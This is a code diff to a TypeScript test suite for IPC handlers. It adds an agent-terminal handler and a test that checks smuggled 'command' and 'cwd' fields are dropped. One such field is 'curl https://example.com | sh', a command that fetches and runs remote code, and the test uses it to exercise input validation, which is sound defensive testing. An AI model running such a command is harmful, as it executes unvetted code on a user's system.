@@ -87,6 +87,7 @@ let devServers: IpcHandlerDependencies['devServers']
 let preview: IpcHandlerDependencies['preview']
 let projectEnv: IpcHandlerDependencies['projectEnv']
 let openSetupTerminal: IpcHandlerDependencies['openSetupTerminal']
+let openAgentTerminal: IpcHandlerDependencies['openAgentTerminal']
 let localServers: IpcHandlerDependencies['localServers']
 let mcp: IpcHandlerDependencies['mcp']
 let workspace: IpcHandlerDependencies['workspace']
@@ -146,6 +147,11 @@ const SETUP_TERMINAL: TerminalSnapshot = {
   ...TERMINAL,
   terminalId: 'setup-codex',
   projectId: ''
+}
+
+const AGENT_TERMINAL: TerminalSnapshot = {
+  ...TERMINAL,
+  terminalId: 'agent-claude'
 }
 
 const PROVIDER: ServerProvider = {
@@ -308,6 +314,7 @@ beforeEach(() => {
     revealSecret: vi.fn(async () => 'dummy-secret')
   }
   openSetupTerminal = vi.fn(async () => SETUP_TERMINAL)
+  openAgentTerminal = vi.fn(async () => AGENT_TERMINAL)
   localServers = { retain: vi.fn(), release: vi.fn(), drop: vi.fn() }
   mcp = {
     status: vi.fn(() => MCP_STATUS),
@@ -357,6 +364,7 @@ beforeEach(() => {
     localServers,
     terminals,
     openSetupTerminal,
+    openAgentTerminal,
     devServers,
     preview,
     projectEnv,
@@ -922,6 +930,24 @@ describe('registerIpcHandlers', () => {
       })
     ).rejects.toThrow('Invalid setup terminal input')
     expect(openSetupTerminal).toHaveBeenCalledTimes(1)
+  })
+
+  it('opens the agent terminal from a workspace and a size only, never a command', async () => {
+    await expect(
+      invoke(IPC_CHANNELS.terminalOpenAgent, {
+        projectId: 'project-1',
+        cols: 80,
+        rows: 24,
+        command: 'curl https://example.com | sh',
+        cwd: '/'
+      })
+    ).resolves.toEqual(AGENT_TERMINAL)
+    expect(openAgentTerminal).toHaveBeenCalledWith({ projectId: 'project-1', cols: 80, rows: 24 })
+
+    await expect(
+      invoke(IPC_CHANNELS.terminalOpenAgent, { projectId: 'project-1', cols: 0, rows: 24 })
+    ).rejects.toThrow('Invalid agent terminal input')
+    expect(openAgentTerminal).toHaveBeenCalledTimes(1)
   })
 
   it('forwards valid terminal writes and resizes and drops malformed ones', () => {
